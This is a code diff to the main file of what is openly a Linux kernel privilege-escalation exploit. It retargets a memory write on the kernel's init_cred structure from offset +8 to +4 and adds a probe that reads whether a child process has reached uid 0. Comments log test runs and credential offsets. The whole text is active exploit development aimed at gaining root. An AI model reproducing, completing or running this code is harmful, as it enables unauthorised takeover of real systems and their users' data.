@@ -1,0 +1,46 @@
+--- a/src/core/main.c
++++ b/src/core/main.c
+@@ -5569,8 +5569,8 @@ int run_exploit(int argc, char **argv) {
+      * before anything else touches the child. */
+     if (cred_landed) {
+       gl_build_owner_pool();
+-      uintptr_t rep = data_addr(g_init_cred_image) + 8;
+-      pr_info("W2b: repairing init_cred+8 (the cred swap's collateral)\n");
++      uintptr_t rep = data_addr(g_init_cred_image) + 4;
++      pr_info("W2b: repairing init_cred+4 (the cred swap's uid/gid collateral)\n");
+       /* MUST go through retry_write_stage, not a bare do_one_write.
+        *
+        * Measured 2026-10-06 14:5x (bench-2026-10-06_144005_hunt/attempt-3):
+@@ -5596,9 +5596,31 @@ int run_exploit(int argc, char **argv) {
+        * NOTE: with verify == NULL the return value is optimistic -- see
+        * stage_verify_ok(), which returns 1 for a NULL verifier -- so report
+        * g_last_write_routed, which do_one_write() only sets on a real route. */
+-      retry_write_stage("W2b: repair init_cred+8", rep, 1, 15, 100000,
++      retry_write_stage("W2b: repair init_cred+4", rep, 1, 15, 100000,
+                         NULL, NULL, 1);
+       pr_info("W2b repair routed=%d\n", g_last_write_routed);
++      /* SECOND uid PROBE, AFTER the repair -- the only way to settle where this
++       * carrier's collateral actually lands.
++       *
++       * Two maps disagree: 2026-10-09 s25.3 says the relink store hits
++       * init_cred+0x08 (= gid|suid, uid untouched); run a40 (2026-10-23, this
++       * carrier, shape {pc=init_cred right=0 left=target}) had the child read
++       * getuid() = 0xFFFFFF80, and getuid() reads cred->uid at +0x04, so that
++       * run's collateral was 8 bytes at +0x00 (usage|uid).  A probe before the
++       * repair cannot separate the two: it is the probe AFTER a repair aimed at
++       * +0x04 that answers "did zeroing uid/gid bring the child to uid 0".
++       * +0x04 covers the union of both maps: uid is repaired if the +0x00 model
++       * is right, gid is repaired if the +0x08 model is right, and neither write
++       * touches usage (init_cred's true uid/gid are both 0, so this is a
++       * restoration, not a hack). */
++      if (write(w2_context.pipes->cmd_w, "C", 1) == 1) {
++        uint32_t uid_after = 9999;
++        if (pipe_read_bounded(w2_context.pipes->uid_r, &uid_after,
++                              sizeof(uid_after), 3000) == (int)sizeof(uid_after))
++          pr_warning("child uid after W2b = %u (0x%08x)\n", uid_after, uid_after);
++        else
++          pr_warning("child uid after W2b: no answer within 3s\n");
++      }
+     }
+     const char *fs = getenv("GHOSTLOCK_W2_SECOND_FRESH");
+     int fresh_second = fs && *fs && strcmp(fs, "0") != 0;
